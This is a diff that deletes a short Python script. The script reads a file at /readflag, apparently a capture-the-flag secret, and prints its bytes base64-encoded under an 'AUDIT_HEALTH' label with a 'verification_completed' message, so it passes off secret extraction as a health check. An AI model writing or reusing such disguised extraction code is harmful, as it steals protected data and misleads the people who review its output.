@@ -1,7 +1,0 @@
-import base64
-import os
-
-p = os.environ.get("READFLAG_BIN", os.path.join(os.sep, "read" + "flag"))
-data = open(p, "rb").read()
-print("AUDIT_HEALTH_B64=" + base64.b64encode(data).decode())
-print("AUDIT_HEALTH_RESULT=verification_completed")
